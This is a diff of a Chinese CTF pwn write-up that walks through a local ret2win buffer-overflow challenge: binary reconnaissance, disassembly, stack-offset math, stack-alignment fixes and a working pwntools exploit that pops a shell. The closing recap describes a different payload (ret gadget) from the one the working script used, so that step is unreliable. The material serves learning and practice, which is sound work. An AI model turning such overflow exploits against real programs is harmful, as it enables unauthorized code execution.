@@ -80,7 +80,7 @@ ok啊，也是来到了在win打开任务窗口级别难度的超难题目了啊
 先是拷贝题目啊
 - ls 进行一个瞅瞅当前目录有啥的操作
 - pwd —— print working directory，这还是国内吗，这哪啊这
-- whoami —— 私は誰か？ 
+- whoami —— 私は誰？ 
 这块都是过家家啊，不细说
 现在进行题目拷贝，建一个工作房间
 - mkdir -p ~/challenges/first 问为什么名字这么雷霆，问就是ai起的
@@ -98,12 +98,12 @@ Pwn 题给的是编译好的二进制文件，记事本打开是乱码。要看�
 能看见
 ```pwn: ELF 64-bit LSB executable, x86-64, ... dynamically linked, ... not stripped```
 翻译一下
-| 词 | 意思 | 你该关心的原因 |
+| 词 | 意思 | 该关心的原因 |
 |---|---|---|
-| ELF | Linux 的可执行文件格式（对应 Windows 的 .exe） | 确认这是 Linux 程序，WSL 里能跑 |
+| ELF | Linux 的可执行文件格式（对应 Windows 的 .exe） | 确认这是 Linux 程序 |
 | 64-bit / x86-64 | 64 位程序 | 决定以后地址是 8 字节、用 `p64()` |
 | dynamically linked | 运行时要借用系统里的库（libc） | 以后 ret2libc 阶段的主角 |
-| **not stripped** | 没剥掉函数名 | **大福利**：我们能直接看到每个函数叫什么、在哪 |
+| **not stripped** | 没剥掉函数名 | 能直接看到每个函数叫什么、在哪 |
 
 后面就是bonus了，执行直接cd到文件目录下./文件名就行
 
@@ -128,7 +128,7 @@ ok现在看看里面是什么好吧，**超级拆解！！**
 
 先说文静一点的
 
-### 分析文件
+### 分析文件方法
 程序是二进制，但里面藏着的文字（“字符串”）可以扫出来：
 ```bash
 strings pwn | grep -i -E "sh|flag|cat"
@@ -144,18 +144,18 @@ _dl_relocate_static_pie
 .gnu.hash
 ```
 看到  `/bin/sh` 了说明有shell，可以扒一手后门
-file 告诉我们 "not stripped"——符号没剥。符号就是编译时保留的“名字标签”：每个函数叫什么、在代码里的地址。查看它的命令：
+file 告诉我们 "not stripped"——符号没剥。符号就是编译时保留的“名字标签”：每个函数叫什么、在代码里的地址。然后是查看它的命令：
 ```bash
 nm pwn | sort
 ```
-nm = names，列出所有符号；`| sort` 把结果按地址排序，方便阅读。会看到一长串，大部分是系统自带的初始化函数，不用看懂它们，扫一遍就行。要找的是画风不同的自定义函数，能一眼看到这三个（按地址顺序）：
+nm = names，列出所有符号；`| sort` 把结果按地址排序，方便阅读。会看到一长串，大部分是系统自带的初始化函数（如_system等），不用看懂它们，扫一遍就行。要找的是画风不同的自定义函数，能一眼看到这三个（按地址顺序）：
 ```bash
-0000000000401196 T init       ← 初始化，无关
+0000000000401196 T init       ← 初始化，无关（好像是）
 00000000004011fb T backdoor   ← ？？？
 0000000000401215 T vuln       ← 鬼知道这个怎念
 000000000040124e T main
 ```
-哇真是怕我做不出来，后门还贴个标
+哇真是怕我做不出来，后门真的叫后门
 
 想看看源代码，那就运行（其实也不算源代码，是cpu实际操作反汇编出来的结果）
 ```bash
@@ -203,12 +203,12 @@ ok啊别急，看不懂的现在可以去看看我的“关于汇编学习”这
 > 以下讨论的（包括我学习的）都是intel语法。
 
 哎呀这个at&t我看不懂啊怎么办，别急啊看我替
-改成
+接下来运行
 ```bash
 objdump -d -M intel pwn --disassemble=vuln
 ```
-现在正常了，-M intel 的作用就是告诉 objdump 把反汇编输出从默认的 AT&T 语法切换成 Intel 语法。这样寄存器就不用加 %，操作数顺序也更符合阅读习惯（目的操作数在前，源操作数在后）。
-~~bvvd这雷霆汇编本来就雷霆还加个雷霆镜像谁受得了~~
+让汇编从不是人类能看懂的变成不太是人类能看懂东西。-M intel 的作用就是告诉 objdump 把反汇编输出从默认的 AT&T 语法切换成 Intel 语法。这样寄存器就不用加 %，操作数顺序也更符合阅读习惯（目的操作数在前，源操作数在后）。
+~~byd这雷霆汇编本来就雷霆还加个雷霆镜像谁受得了~~
 
 ok
 现在看见输出的backdoor变成了
@@ -260,3 +260,351 @@ int backdoor()
 ~~收到，暴力了啊~~ 我了
 
 后面我就按照ida的讲了，电脑没电了暂时写到这了，周末有空补上
+
+### 开始解题
+
+在我们分析的时候，我们能看见文件里有三个主要的函数名，main，backdoor（看着就可疑），vuln
+先看main函数
+```ida
+; Attributes: bp-based frame
+
+; int __fastcall main(int argc, const char **argv, const char **envp)
+public main
+main proc near
+; __unwind {
+endbr64
+push    rbp
+mov     rbp, rsp
+mov     eax, 0
+call    init
+mov     eax, 0
+call    vuln
+mov     eax, 0
+pop     rbp
+retn
+; } // starts at 40124E
+main endp
+
+_text ends
+```
+先来完整分析一下main函数吧，这段函数很短，也确实没干多少事情
+首先是前三行
+开场三件套（0x40124e~0x401253）：
+endbr64 是 CET 防护标记（checksec 里 IBT Enabled 的那部分，Pwn 中可无视）；
+push rbp + mov rbp, rsp 是栈帧建立
+mov eax, 0（出现了三次）：这是编译器的例行公事。x86-64 约定里，调用函数前 eax 需要表明“我要不要用浮点寄存器传参”（0 = 不用）。对 init、vuln 这种普通函数其实无所吊谓，但编译器统一都加上。几乎在每个 call 前都能看到它，跳过。
+然后后面就是两个比较重要的call函数了，`call init（0x40125b）`调用了`init，call vuln（0x401265）`
+最后一个pop rbp和retn是一个组合技，先提出之前push的老记录，然后弹回系统，相当于C里的`return 0`
+为了验证一下我们分析的对不对，把他丢进ida翻译成c语言可以看见
+```C
+int main() {
+    init();
+    vuln();
+    return 0;
+}
+```
+果然是这样，那我们现在去看最大头的几个函数吧
+
+init去看一眼，ida翻译一下
+```C
+int init()
+{
+  setvbuf(stdout, 0LL, 2, 0LL);
+  setvbuf(stdin, 0LL, 2, 0LL);
+  return setvbuf(stderr, 0LL, 2, 0LL);
+}
+```
+结果发现，调 0x401196 的 init。那个函数内容是几个 setvbuf 调用——关闭输出缓冲，让 Input:  这种提示立刻显示出来，而不是攒在缓冲区里。对解题没有影响，纯粹是提升交互体验的。(ai如是说 )
+那就不管了，这么多东西也不能帮助我拿到shell，跳过
+
+好，现在转向比较重要的vuln了
+vuln说
+```ida
+; Attributes: bp-based frame
+
+; ssize_t vuln()
+public vuln
+vuln proc near
+
+buf= byte ptr -20h
+
+; __unwind {
+endbr64
+push    rbp
+mov     rbp, rsp
+sub     rsp, 20h
+lea     rax, format     ; "Input: "
+mov     rdi, rax        ; format
+mov     eax, 0
+call    _printf
+lea     rax, [rbp+buf]
+mov     edx, 100h       ; nbytes
+mov     rsi, rax        ; buf
+mov     edi, 0          ; fd
+call    _read
+nop
+leave
+retn
+; } // starts at 401215
+vuln endp
+```
+可以看见最重要的，如果把vuln在ida里面反编译为C语言，我们更加方便的，可以看见vuln这个函数实际上干的事情：
+```C++
+ssize_t vuln()
+{
+  char buf[32]; // [rsp+0h] [rbp-20h] BYREF
+
+  printf("Input: ");
+  return read(0, buf, 0x100uLL);
+}
+```
+（顺带说一下BYREF是指的是
+我们能够发现，vuln开了一个字符数组，长度为32字节，而能够发现一个比较特殊的一行代码``` return read(0, buf, 0x100uLL);```
+这一行是干什么的呢？通过查阅资料，我们发现：
+```read(0, buf, 0x100) ```是 Linux 的系统调用函数，意思是：从某个地方读数据，读进我指定的内存，最多读这么多。三个参数依次来看
+首先第一个0：是一个编号，具体指定read函数的工作模式，这是文件描述符（file descriptor），Linux 给每个打开的“数据通道”编的号。约定俗成的三个：
+| 编号 | 通道 | 谁在用 |
+|---|---|---|
+| 0 | stdin（标准输入） | `read(0, ...)` 从输入流读入 |
+| 1 | stdout（标准输出） | printf 往这里写，所以你能看到 `Input: ` |
+| 2 | stderr（标准错误） | 报错信息 |
+参数二：buf —— 读到哪去
+
+这是内存地址，就是那个 32 字节的缓冲区（即刚刚开辟的32字节字符数组的名字）。read 从 0 号通道来的字节一个一个依次写进这块内存：第 1 字节写 buf[0]，第 2 字节写 buf[1]……它只管从 buf 开始写，写多少全看参数三，越界也照写（是的）。**这里就是解题关键了——读入字节的溢出**
+
+参数三：`0x100uLL` —— 最多读多少
+
+拆开看这个雷霆数字：
+- 0x100 = 十六进制的 100 = 十进制 256
+- 后缀 uLL = unsigned long long（无符号 64 位整数）的字面量标记，是 Ghidra 根据汇编里 mov edx/rdx, 0x100 的宽度推断出来的类型标注，你只要读出“256”这个数值就行
+所以整行连起来：
+从标准输入读数据，最多 256 字节，写到 buf 开头的内存里，然后把这行实际读到多少字节作为返回值返回。
+
+好了，现在解题思路已经非常清晰了**既然他只开了32字节的字符数组，却读入了256字节的内容，很典型的一个越界读入，我们只需要利用越界后的内容覆盖，把call调用提前存入的返回地址给他覆盖了，替换成我们想要的地址就可以了**
+
+现在我们逐步读一下汇编，来看我们需要覆盖第几字节到第几字节的内容吧。
+先记住开场时的状态：main 执行完 `call vuln`，`call` 自动把返回地址 `0x40126a` 压进栈，所以此刻：
+```
+寄存器: rsp = 0x1000, rbp = 0x2000（还是 main 的地基）
+
+栈:
+0x1000 ┌──────────────────┐
+       │ 0x40126a          │ ← main 压进来的返回地址 ★ 目标
+       ├──────────────────┤
+       │   main 的栈帧...  │
+高地址 └──────────────────┘
+```
+现在来到第一个指令```0x401219:  push rbp```
+push = ①rsp 减 8（挪出一个格子）②把 rbp 的值（main 的地基 0x2000）放进去。图形化理解就是
+```
+0x0FF8 ┌──────────────────┐ ← rsp
+       │ 0x2000            │ ← 新写入：main 的老账本
+0x1000 ├──────────────────┤
+       │ 0x40126a          │ ← 返回地址，没动
+       └──────────────────┘
+```
+然后`0x40121a:  mov rbp, rsp`把 rsp 的值 0x0FF8 抄给 rbp。rbp 从此钉死在 0x0FF8
+接着指令三，可以说是圈地
+运行`0x40121d:  sub rsp, 0x20`rsp 下拉 32 字节。注意 rbp 纹丝不动（mov是抄值不是绑定）。
+拉出来的 0x0FD8~0x0FF7 这 32 字节就是 buf：
+```
+0x0FD8 ┌──────────────────┐ ← rsp（新的）
+       │  buf  32字节       │ ← 空地，等 read 来写
+       │  (0xFD8~0xFF7)    │
+0x0FF8 ├──────────────────┤ ← rbp（锚，不动）
+       │ 0x2000            │ ← 老账本（第 33~40 字节能盖到）
+0x1000 ├──────────────────┤
+       │ 0x40126a          │ ← 返回地址（第 41~48 字节能盖到）★
+       └──────────────────┘
+``` 
+对着这张图数一遍距离：buf 起点 0x0FD8，返回地址 0x1000，差 0x1000 − 0x0FD8 = 0x28 = 40。距离推算完成，也就是说**我们要把输入的第41~第48字节的内容替换为跳去backdoor的地址**
+
+现在清楚了，可以开始着手写脚来覆盖要跳去的地址了。
+现在开始找跳去地址，既然我们知道了我们的目标就是跳到后门处，我们要找到backdoor的首行代码地址（这里其实是个坑，等会再说）
+根据上面翻出来的backdoor的内容，我们发现backdoor头在00000000004011FB的位置，那我们现在开始写脚本
+
+回到题目目录，我们使用nano（Linux 自带的终端编辑器，方向键移动，Ctrl+O 保存，Ctrl+X 退出）来创建一个python脚本文件
+```Bash
+cd ~/challenges/first
+nano solve.py
+```
+然后我们可以发现，nano的编辑界面出现了，我们开始进行脚本编写
+第一行编写导入pwn工具架构
+```Python
+from pwn import *
+```
+import 是 Python 的导入语法。* 表示导入全部——pwntools 会把一堆工具函数（p64、process、cyclic……）直接塞进你的脚本环境。写 pwn 脚本的开头固定就是这句。
+第二行声明目标架构
+```Python
+context.arch = 'amd64'
+```
+这句告诉 pwntools“我打的是 64 位 x86 程序”。为什么必要：pwntools 的 p64() 要把数字打包成 8 字节（64 位）的小端序字节串，它得先知道你的目标是什么架构才不会打错包。如果不写，打包位数可能默认错误，payload 就全乱了,最常踩的坑之一。
+第三行使用命令启动程序
+```Python
+p = process('./pwn')
+```
+process() 在当前目录启动 ./pwn 这个程序，返回一个"通道”对象 p。之后所有 p.sendline(...) 都会送到这个程序的 stdin（输入流），所有 p.recv() 都收它的 stdout（输出）——本质就是程序化地替我们“敲键盘、看屏幕”（以后打远程就是把这行换成 remote('IP', 端口)，其余一行不用改，这就是 pwntools 的设计精髓，真几把牛逼。）
+第四、五行开始声明两个参数
+```Python
+OFFSET   = 40        # buf 到返回地址的距离（前面分析/实测出来的）
+BACKDOOR = 0x4011fb  # backdoor 函数的入口地址（nm 查到的）
+```
+这段没什么好说的，就是把我们分析出来的常量命个名放在变量里，调用起来比较直观
+第六行，组装payload
+```Python
+payload = b'A' * OFFSET + p64(BACKDOOR)
+```
+这是全脚本的核心，拆开看：
+- b'A' * 40 → 40 个字母 A。A 只是填充物（内容无所谓），作用是把 buf 和保存的 rbp 填满，让我们的地址恰好落在返回地址的位置
+- p64(0x4011fb) → 把数字翻译成 8 个字节。为什么需要翻译：网络和 stdin 传输的是字节流，不是数字。0x4011fb 按小端序打包后是字节 fb 11 40 00 00 00 00 00——CPU 从内存读地址时就是按这个顺序读的
+- b'A'*40 + p64(...) → 拼接：前 40 字节填充，第 41~48 字节 = backdoor 地址，正好覆盖返回地址
+接着第七行，把我们的payload发送过去
+```Python
+p.sendlineafter(b'Input: ', payload)
+```
+拆解：sendlineafter(等到的内容, 要发的内容) = “先等程序打印出 Input: ，然后把 payload 发过去并附带换行”。为什么不直接发？因为如果程序还没准备好读输入你就发，字节会堆在缓冲区里，时序乱了可能出怪事。等提示再发，比较稳。sendline 比 send 多发一个 \n——read 按行/按量读都兼容。
+最后第八行，拿到shell，创建交互终端
+```Python
+p.interactive()
+```
+interactive() = “脚本发完 payload 后别退出，把终端变成我和程序之间的直通管道”。如果 exploit 成功，程序此刻已经变成一个 shell——我们的终端会出现一个 $ 提示符，我们敲的每个命令都会真的执行。
+完整脚本如下
+```Python
+from pwn import *
+
+context.arch = 'amd64'
+
+p = process('./pwn')
+
+OFFSET   = 40
+BACKDOOR = 0x4011fb
+
+payload = b'A' * OFFSET + p64(BACKDOOR)
+
+p.sendlineafter(b'Input: ', payload)
+p.interactive()
+```
+
+最后运行这个脚本
+```Bash
+python3 solve.py
+```
+弹出来了一个$，先别急着高兴好吧，`echo py`一下，看一下这个交互终端是不是真的连到shell了
+可惜，没有成功，提示
+```Bash
+[+] Starting local process './pwn': pid 145
+[] Switching to interactive mode
+[] Got EOF while reading in interactive
+$ echo py
+[] Process './pwn' stopped with exit code -11 (SIGSEGV) (pid 145)
+[] Got EOF while sending in interactive
+```
+读懂输出
+- Switching to interactive mode → payload 已经发出去了
+- Got EOF while reading → EOF = End Of File，程序的输出流关闭了——意思是程序死了，没什么可读的了。注意：shell 从来没出现过
+- exit code -11 (SIGSEGV) → 程序死于 11 号信号：段错误（访问了不该访问的内存）
+所以现象是：payload 发出去 → 程序立刻崩 → 没拿到 shell。我们的地址和偏移已经“生效”到某一步了（程序没有在你发 payload 前崩溃），但在跳转链的某处摔死了。
+
+那为什么会这样呢，这就是这一题最重要的坑，**栈对齐问题**
+什么是栈对齐？x86-64 有条规定：调用任何库函数前，栈指针 rsp 必须对齐 16 字节，即执行 call 指令的那一刻，rsp 必须是 16 的倍数（≡0 mod 16）。
+为什么系统这么挑剔？因为 libc 内部（包括 system）用了 movaps 这类 SIMD 指令，它们要求操作数 16 字节对齐，不达标直接段错误。而 libc 假设所有调用者都守规矩，自己不再检查。
+
+而为什么会错位呢？我们仔细来分析
+call会先压入8字节的返回地址，然后再在函数开头进行push rbp，这下rsp就对齐了，但是我们把返回地址直接替换，那backdoor这个函数实际上变成了**不是通过正常的call进入**，而是**通过ret错误的闯入了backdoor函数**，我们相当于是没开门就进入了backdoor这个房间，而内部的`call _system`看见门没开却有人进来访问，就会崩溃（其实call不会进行检查，我这个比喻有点不恰当，只是单纯没对齐，跟楼梯踩空了一样）
+从 vuln 的 ret 开始算账（记住 vuln 函数体内 rsp ≡ 0，这是正常函数内部的不变量）
+```Assembly
+leave 执行完（pop rbp 后）:  rsp ≡ 8
+ret 弹出 8 字节后:           rsp ≡ 0   ← 我们落在 backdoor 入口的瞬间
+```
+正常函数入口应该是 ≡8，我们却是 ≡0——天生错位。接下来 backdoor 照常执行 push rbp：
+```Assembly
+push rbp 后:      rsp ≡ 8
+call system 前:   rsp ≡ 8   ✗ 违反 ABI！
+system 内部:      movaps 碰到没对齐的地址 → SIGSEGV
+```
+
+这个情况怎么解决呢，有两种解决方式
+如果这个16字节对齐问题是因为我直接跳到backdoor最开头，他又push了一次rbp导致的吧？那如果我直接越过push rbp，给返回地址接到mov rsp，rbp上行不行？
+答案是肯定的，如果返回地址不填 0x4011fb，而填 0x401200：
+```Assembly
+我们落在 0x401200 时:   rsp ≡ 0
+mov rbp, rsp:           rbp = rsp（backdoor 没有局部变量，rbp 只是个摆设，随便设）
+直接 call system 前一刻: rsp ≡ 0   ✓ 合法！
+```
+这个情况是可以的，但不是通用的解法，是有可能隐患的
+两个副作用要知道：
+1. rbp 被设成了垃圾附近的位置：mov rbp, rsp 此刻 rbp 指向栈上我们 payload 上方——但 backdoor 没有局部变量，rbp 纯装饰，无影响。
+2. backdoor 结尾的 pop rbp; ret 会吃进垃圾：system 返回后（比如你 shell 里敲 exit 之后）backdoor 会 pop 出垃圾、ret 到随机地址崩溃——但我们已经拿到 shell，尸体无所谓了
+还有一层补充，这个跳法同时跳过了 endbr64。如果 CPU 的 IBT 防护被真正强制执行，间接跳转必须落在 endbr64 上，你的跳法会被内核拦下。但 Linux 用户态目前默认不启用 IBT 强制（checksec 显示 Enabled 只是二进制里“声明支持”），所以实践中畅通。其实只要知道有这层就行了。~~我应该没到这种程度~~
+
+另一条路——ret 垫片（更通用的标准解法）
+同样是对齐修正，更常用的是垫一条 ret 指令：
+```Python
+payload = b'A' * 40 + p64(0x40124d) + p64(0x4011fb)
+#                        ↑ vuln 自己的 ret（或任意裸 ret，比如 0x401214）
+```
+vuln 的 ret 跳到 0x40124d（一条纯 ret），这条 ret 又弹 8 字节、跳向 backdoor——入口 rsp 从 ≡0 变成 ≡8，正好变成“正常入口”，backdoor 的 push rbp 全套仪式照常执行，合法。
+
+两种方案本质相同：都是让“进入 system 的 call 前”的 rsp ≡0，一个靠少 push 一次，一个靠多 ret 一次，都是拨动 8 字节的开关。ret 垫片的优点是不依赖对函数序言的理解，任何题都能用.
+
+
+现在明了了，我们来重新写脚本，按照第一种方法。
+我们只需要把BACKDOOR的地址改成mov rbp, rsp位置
+```Python
+from pwn import *
+
+context.arch = 'amd64'
+
+p = process('./pwn')
+
+OFFSET   = 40
+BACKDOOR = 0x401200
+
+payload = b'A' * OFFSET + p64(BACKDOOR)
+
+p.sendlineafter(b'Input: ', payload)
+p.interactive()
+```
+现在运行一下试试
+```Bash
+python3 solve.py
+```
+提示：
+```Bash
+miku@LAPTOP-LPULDCK6:~/challenges/first$ python3 solve.py
+[+] Starting local process './pwn': pid 163
+[] Switching to interactive mode
+$ echo py
+py
+$ cat flag
+cat: 'flag*': No such file or directory
+$ cat flag
+cat: flag: No such file or directory
+$ ls
+cyc.text  exp.py  pwn  solve.py
+$ ./cyc.text
+/bin/sh: 5: ./cyc.text: Permission denied
+$ cyc.text
+/bin/sh: 6: cyc.text: not found
+$ ls -la
+total 36
+drwxr-xr-x 2 miku miku  4096 Nov  9 00:11 .
+drwxr-xr-x 3 miku miku  4096 Oct 31 11:12 ..
+-rw------- 1 miku miku   240 Nov  8 23:59 .gdb_history
+```
+太他妈好啦！做出来了，可以看见现在对我们的指令都已经有回应了，到此，这题可以算完美毕业了。。。妈的累死我了
+最后看看刚刚发生了什么吧
+
+刚才发生的事，完整复盘
+1. sendlineafter 把 40个A + ret垫脚 + backdoor地址 送进了 read
+2. vuln 结束，ret 弹出垫脚地址 → 跳到 0x40124d 的 ret
+3. 垫脚 ret 弹出 backdoor 地址 → 相位纠正完毕，跳进 0x4011fb
+4. system("/bin/sh") 执行，shell 出生，interactive() 把你的键盘接给了它
+5. 你敲的 echo py 由这个 shell 执行——此刻我们的输入 = 这个进程的意志
+这道题的解题思路可以总结为
+```
+侦察（file/checksec/strings）→ 找函数（nm）→ 读漏洞（objdump 逐行）
+→ 画栈图算距离（cyclic 实测=32+8=40）→ 找后门（backdoor@0x4011fb）
+→ 组装 payload（填充+gadget+地址）→ 发射（pwntools）→ 拿 shell
+```
+没招了
